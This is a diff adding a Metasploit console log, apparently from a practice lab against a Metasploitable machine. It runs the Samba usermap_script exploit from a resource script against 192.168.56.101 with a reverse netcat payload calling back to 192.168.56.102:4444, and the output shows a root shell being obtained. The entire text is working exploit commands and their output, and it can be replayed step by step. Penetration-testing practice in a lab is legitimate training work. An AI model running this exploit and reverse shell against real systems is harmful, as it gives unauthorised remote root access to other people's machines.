@@ -1,0 +1,20 @@
+[1m[34m[*][0m Processing expl_02_samba.rc for ERB directives.
+resource (expl_02_samba.rc)> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+resource (expl_02_samba.rc)> set RHOSTS 192.168.56.101
+[0mRHOSTS => 192.168.56.101
+resource (expl_02_samba.rc)> set RPORT 445
+[0mRPORT => 445
+resource (expl_02_samba.rc)> set PAYLOAD cmd/unix/reverse_netcat
+[0mPAYLOAD => cmd/unix/reverse_netcat
+resource (expl_02_samba.rc)> set LHOST 192.168.56.102
+[0mLHOST => 192.168.56.102
+resource (expl_02_samba.rc)> set LPORT 4444
+[0mLPORT => 4444
+resource (expl_02_samba.rc)> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.102:4444 
+[1m[34m[*][0m Command shell session 1 opened (192.168.56.102:4444 -> 192.168.56.101:42881) at 2026-12-07 19:46:34 -0500
+
+[0muid=0(root) gid=0(root)
+root
+metasploitable
